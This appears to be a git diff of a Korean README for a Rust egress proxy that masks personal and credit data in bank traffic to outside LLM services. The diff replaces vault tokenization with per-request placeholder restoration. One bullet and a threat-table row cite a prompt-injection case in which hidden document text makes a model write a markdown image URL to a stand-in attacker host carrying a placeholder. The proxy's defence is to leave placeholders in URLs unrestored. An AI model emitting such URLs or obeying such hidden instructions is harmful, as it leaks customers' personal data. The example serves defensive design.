@@ -5,7 +5,7 @@
 ![License](https://img.shields.io/badge/license-Apache--2.0-blue)
 
 **금융권 내부망 → 외부 LLM/SaaS 호출 사이에 두는 개인(신용)정보 마스킹 Egress 프록시**와,
-그 밑을 받치는 Rust 토큰화 코어·위변조 탐지 감사로그입니다.
+그 밑을 받치는 Rust 탐지·마스킹 코어, 위변조를 드러내는 감사로그입니다.
 
 > **In English.** A drop-in Rust egress proxy for Korean financial institutions
 > that now may call LLM/SaaS APIs from internal networks. It strips resident
@@ -68,7 +68,8 @@ flowchart LR
   subgraph OTV
     P --> D[detect: 탐지+검증]
     D --> M[mask: 정책 적용]
-    M -.tokenize.-> V[(vault: AES-256-GCM<br/>envelope + DEK 회전)]
+    M -.restore 모드.-> R[restore: 요청 단위 표, 메모리에만]
+    R -.응답 속 표시를 원문으로.-> App
     P --> A[(audit: SHA-256 해시체인)]
   end
   P -->|마스킹된 본문만| U[외부 LLM / SaaS]
@@ -76,7 +77,7 @@ flowchart LR
 
 | crate | 역할 |
 |---|---|
-| [`otv-core`](crates/otv-core) | `detect` 탐지기, `mask` 정책 엔진, `vault` 가역 토큰화, `audit` 해시체인 로그 |
+| [`otv-core`](crates/otv-core) | `detect` 탐지기, `mask` 정책 엔진, `restore` 요청 단위 복원, `audit` 해시체인 로그 |
 | [`otv-proxy`](crates/otv-proxy) | axum 기반 리버스 프록시, `scan`/`verify-audit` CLI |
 | [`otv-bench`](crates/otv-bench) | 라벨링된 합성 코퍼스, 정밀도/재현율 측정, CI 회귀 기준 |
 
@@ -114,22 +115,23 @@ macOS에서 자모로 풀린 한글은 다시 합치고, 문자열 속 `\ud64d` 
 
 **고유식별정보는 부분 마스킹 금지.** 주민·외국인등록번호, 여권번호, 운전면허번호가 대상입니다. `900101-1******`은 화면 표시용으로 흔하지만 생년월일과 성별이
 그대로 남습니다. 외부 반출 경로에서는 `partial`을 정책으로 지정하면 기동을 거부하고(`--mode partial`은
-이 종류들만 자동으로 `redact`), `redact`나 `tokenize`만 허용합니다.
+이 종류들만 자동으로 `redact`), `redact`나 `restore`만 허용합니다.
 
 **기본은 비가역 마스킹.** `redact`(기본) · `partial`(`****-****-****-1111`) ·
-`tokenize` 세 모드가 있고, 외부로 가역 토큰을 내보내는 `tokenize`는 명시적으로 켜야 합니다.
+`restore`(번호를 붙여 보내고 응답에서 되돌림) 세 모드를 종류별로 고릅니다. 어느 모드든 밖으로 나간 본문만으로는
+원문을 알 수 없습니다(`partial`이 남기는 자리 제외).
 
-**FPE 대신 랜덤 볼트 토큰.** 카드번호에 BIN과 끝 4자리를 보존하는 FF1 형식보존암호화를 쓰면
-암호화 대상이 가운데 6자리(8자리 BIN이면 4자리)뿐이라 NIST SP 800-38G Rev.1의 최소 도메인
-요건(radix^minlen ≥ 10⁶)에 겨우 걸치거나 미달하고, 보존된 자리는 그대로 노출됩니다. OTV는 값과 무관한 96비트 랜덤 토큰을
-발급하고 원문은 볼트에 암호화해 둡니다.
-
-**볼트 암호화.**
-- AES-256-GCM, 토큰 문자열을 AAD로 묶어 암호문을 다른 토큰에 옮겨 붙이는 공격을 막습니다.
-- DEK는 생성 즉시 KEK로 래핑(envelope). MVP에서는 KEK를 메모리 키로 두고 `Kek` 타입으로 경계를 분리했습니다.
-- 랜덤 96비트 nonce의 GCM 키당 안전 한도(2³²)보다 충분히 낮은 **2³⁰회 사용 시 DEK 자동 회전**, 이전 DEK는 복호화용으로 유지.
-- 동일 값은 동일 토큰(조인 유지)이 되도록 별도 키의 HMAC-SHA256 blind index로 조회. 원문 해시는 저장하지 않습니다.
-- 키 메모리는 `zeroize`로 해제 시 소거.
+**볼트 대신 요청 단위 복원.** `[REDACTED:NAME]`만 보내면 LLM은 고객 둘을 구별하지 못하고, 답변에도 누구
+이야기인지 남지 않습니다. `restore` 모드는 한 요청 안에서 값마다 번호를 붙이고(`[REDACTED:NAME_1]`, 같은 값은 같은
+번호), 응답에 돌아온 표시를 원문으로 바꿔 호출자에게 줍니다.
+- 번호표는 요청이 끝날 때까지 메모리에만 있고, 끝나면 지웁니다(`zeroize`). 저장할 키도, 유출될 볼트도 없습니다.
+  밖으로 나간 번호는 다른 요청에서 아무 뜻도 없습니다.
+- 스트리밍(SSE) 응답은 `[REDACTED:NA` / `ME_1]`처럼 어디서든 잘려 오므로, 표시일 수 있는 끝부분만 잠깐 들고 있다가
+  나머지가 오면 바꿉니다.
+- **URL 안의 표시는 바꾸지 않습니다.** 문서에 숨은 지시문이 `![](https://공격자/?q=[REDACTED:NAME_1])`을 쓰게
+  만들면, 원문을 채우는 순간 화면에 그리면서 밖으로 나가기 때문입니다.
+- 되돌리지 못하는 응답(압축, 32 MiB 초과, NDJSON)은 표시가 남은 채로 전달합니다. 모델이 서명한 사고 과정(`thinking`)도
+  손대지 않습니다.
 
 **감사로그.** JSON Lines, 각 항목의 `hash = SHA-256(hash 필드를 뺀 정규화 JSON)`,
 `prev_hash`로 연결. 중간 수정·삭제·순서 변경을 검출하고, 체인이 깨진 로그에는 이어 쓰기를
@@ -337,11 +339,10 @@ Presidio는 외국 인명까지 포함한 이름 재현율이 훨씬 높습니�
 | 두 프로세스가 같은 로그에 기록해 체인이 갈라짐 | 배타적 파일 잠금, 쓰기 실패 후 추가 기록 거부, 권한 0600 |
 | 로그 전체 재작성 | 항목별 Ed25519 서명(`--audit-key`), 외부 앵커 대조 |
 | 로그 꼬리 절단 | 외부 앵커 대조(`--anchor`) |
-| 볼트 암호문 교체·변조 | GCM 인증 + 토큰 AAD 바인딩 |
-| 볼트 유출 시 토큰↔원문 추측 | 랜덤 토큰, 키드 blind index |
+| 문서에 숨은 지시문이 답변의 URL에 원문을 싣게 함 | URL 안의 표시는 복원하지 않음 |
 
 범위 밖(로드맵): 응답 본문 검사, 외국 인명·드문 한국 이름(NER), 한글·띄어쓰기로 풀어 쓴 숫자, 계좌번호 외부 검증,
-TLS 가로채기 방식 forward proxy, KMS/HSM 연동, 볼트 영속화. 이름은 문맥이 있을 때만 잡습니다.
+TLS 가로채기 방식 forward proxy, KMS/HSM 연동. 이름은 문맥이 있을 때만 잡습니다.
 취약점 제보는 [SECURITY.md](SECURITY.md)를 보세요.
 
 ## 빠른 시작
@@ -361,7 +362,7 @@ cargo run -p otv-proxy -- serve --upstream https://api.example.com --policy exam
 ```
 
 환경변수: `OTV_LISTEN`, `OTV_UPSTREAM`, `OTV_AUDIT_LOG`, `OTV_AUDIT_KEY`, `OTV_MODE`, `OTV_POLICY`,
-`OTV_MAX_BODY`, `OTV_TIMEOUT_SECS`, `OTV_LOG_FORMAT=json`, `OTV_ALLOW_EPHEMERAL_VAULT`,
+`OTV_MAX_BODY`, `OTV_TIMEOUT_SECS`, `OTV_LOG_FORMAT=json`, 
 `OTV_ALLOW_BINARY_ATTACHMENTS`, `OTV_TLS_CERT`, `OTV_TLS_KEY`, `OTV_TLS_CLIENT_CA`, `OTV_ALLOW_PLAINTEXT`,
 `OTV_HEALTH_URL`, `OTV_HEALTH_CA`.
 
@@ -397,10 +398,7 @@ Deployment 대신 StatefulSet으로 파드마다 볼륨을 두고, 각 파드의
 ## 로드맵
 
 - [x] URL 경로·쿼리·헤더 검사, 리다이렉트 차단, 정책 파일, 외부 앵커 검증
-- [ ] 토큰 재식별(rehydration): LLM 응답 속 토큰을 내부 호출자에게만 원문으로 복원
-- [ ] Merkle 체크포인트 + 포함 증명
-- [ ] Cedar 정책(kind·목적·호출자별 모드, 역토큰화 권한)
-- [ ] KMS/HSM `KeyProvider` 트레이트, 볼트 영속화(PostgreSQL)
+- [x] 요청 단위 복원: 응답 속 표시를 호출자에게만 원문으로(스트리밍 포함)
 - [x] 이름·주소 탐지(사전 + 문맥), 유선·070 전화
 - [x] 외부 데이터(KLUE·NSMC·Faker)로 Presidio·korean-pii와 비교
 - [ ] 이름 재현율: 선택적 NER 사이드카, 금융 도메인 평가 세트
@@ -411,7 +409,6 @@ Deployment 대신 StatefulSet으로 파드마다 볼륨을 두고, 각 파드의
 - [x] 여권·운전면허·사업자등록번호 탐지기
 - [x] 비밀정보(API 키·비밀번호·개인키) 유출 차단
 - [ ] 감사로그 그룹 커밋(배치 fsync)
-- [ ] 키 교체 시 재토큰화 배치
 
 ## License
 
